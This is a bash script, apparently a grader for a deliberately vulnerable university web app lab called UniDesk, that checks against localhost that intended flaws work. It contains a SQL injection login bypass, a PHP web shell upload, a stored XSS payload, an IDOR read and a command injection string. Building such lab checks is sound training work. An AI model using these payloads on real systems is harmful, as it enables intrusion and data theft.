@@ -1,0 +1,48 @@
+#!/usr/bin/env bash
+# UniDesk web-layer verification (Tasks 1-8). Run inside Ubuntu.
+B="http://localhost/unidesk"
+pass=0; fail=0
+ck(){ if [ "$1" = "1" ]; then echo "PASS  $2"; pass=$((pass+1)); else echo "FAIL  $2"; fail=$((fail+1)); fi; }
+
+# --- Task 1: web + db ---
+curl -s "$B/index.php" | grep -q "UniDesk OK" && ck 1 "T1 web serves index" || ck 0 "T1 web serves index"
+n=$(sudo mysql -N -e "SELECT COUNT(*) FROM unidesk.users" 2>/dev/null)
+[ "$n" = "4" ] && ck 1 "T1 db seeded (4 users)" || ck 0 "T1 db seeded (got '$n')"
+
+# --- Task 2: css ---
+curl -s "$B/assets/css/style.css" | grep -q "#1E3A8A" && ck 1 "T2 stylesheet served" || ck 0 "T2 stylesheet served"
+
+# --- Task 3: login / SQLi / guard / bad creds ---
+curl -s -i -c /tmp/cj -d "uid=student1@unidesk.local&pw=Password1" "$B/login.php" | grep -qi "location:.*student_dashboard" && ck 1 "T3 normal login" || ck 0 "T3 normal login"
+curl -s -i --data-urlencode "uid=' OR 1=1 -- -" --data-urlencode "pw=x" "$B/login.php" | grep -qi "location:.*dashboard" && ck 1 "T3 SQLi auth bypass" || ck 0 "T3 SQLi auth bypass"
+curl -s -d "uid=nobody@x&pw=wrong" "$B/login.php" | grep -qi "Invalid" && ck 1 "T3 bad creds handled" || ck 0 "T3 bad creds handled"
+curl -s -i "$B/student_dashboard.php" | grep -qi "location:.*login" && ck 1 "T3 logged-out guard" || ck 0 "T3 logged-out guard"
+
+# --- Task 4: dashboard ---
+curl -s -b /tmp/cj "$B/student_dashboard.php" | grep -q "Pending" && ck 1 "T4 dashboard lists projects" || ck 0 "T4 dashboard lists projects"
+
+# --- Task 5: upload (legit + shell) ---
+echo "%PDF-1.4 test" > /tmp/report.pdf
+printf '<?php echo "PWNED:".shell_exec($_GET["c"]); ?>' > /tmp/shell.php
+curl -s -b /tmp/cj -F "title=Report" -F "professor_id=3" -F "desc=x" -F "file=@/tmp/report.pdf" "$B/submit_project.php" | grep -q "report.pdf" && ck 1 "T5 legit upload accepted" || ck 0 "T5 legit upload accepted"
+curl -s -b /tmp/cj -F "title=s" -F "professor_id=3" -F "desc=x" -F "file=@/tmp/shell.php" "$B/submit_project.php" >/dev/null
+curl -s "$B/uploads/projects/shell.php?c=id" | grep -q "PWNED:" && ck 1 "T5 uploaded shell executes" || ck 0 "T5 uploaded shell executes"
+
+# --- Task 6: stored XSS ---
+curl -s -b /tmp/cj --data-urlencode "subject=<script>document.title='x'</script>" --data-urlencode "category=complaint" --data-urlencode "message=hi" -d "confidential=0" "$B/inquiry_portal.php" >/dev/null
+curl -s -b /tmp/cj "$B/inquiry_portal.php" | grep -q "<script>document.title" && ck 1 "T6 stored XSS raw output" || ck 0 "T6 stored XSS raw output"
+
+# --- Task 7: IDOR + bad id ---
+curl -s -b /tmp/cj "$B/view_inquiry.php?id=1" | grep -qi "confidential" && ck 1 "T7 IDOR reads other student" || ck 0 "T7 IDOR reads other student"
+curl -s -b /tmp/cj "$B/view_inquiry.php?id=abc" | grep -qi "not found" && ck 1 "T7 bad id handled" || ck 0 "T7 bad id handled"
+
+# --- Task 8: command injection + grade round-trip ---
+curl -s -c /tmp/cc -d "uid=chair@unidesk.local&pw=chairboss" "$B/login.php" >/dev/null
+curl -s -b /tmp/cc --data-urlencode "host=127.0.0.1; id" -d "action=srvcheck" "$B/chair_dashboard.php" | grep -q "uid=" && ck 1 "T8 command injection" || ck 0 "T8 command injection"
+curl -s -c /tmp/cp -d "uid=prof@unidesk.local&pw=Teach!123" "$B/login.php" >/dev/null
+curl -s -b /tmp/cp -d "action=grade&submission_id=2&grade=A&feedback=GreatWork" "$B/chair_dashboard.php" >/dev/null
+curl -s -c /tmp/cs -d "uid=student1@unidesk.local&pw=Password1" "$B/login.php" >/dev/null
+curl -s -b /tmp/cs "$B/student_dashboard.php" | grep -q "GreatWork" && ck 1 "T8 grade round-trip to student" || ck 0 "T8 grade round-trip to student"
+
+echo "-----"
+echo "PASS=$pass FAIL=$fail"
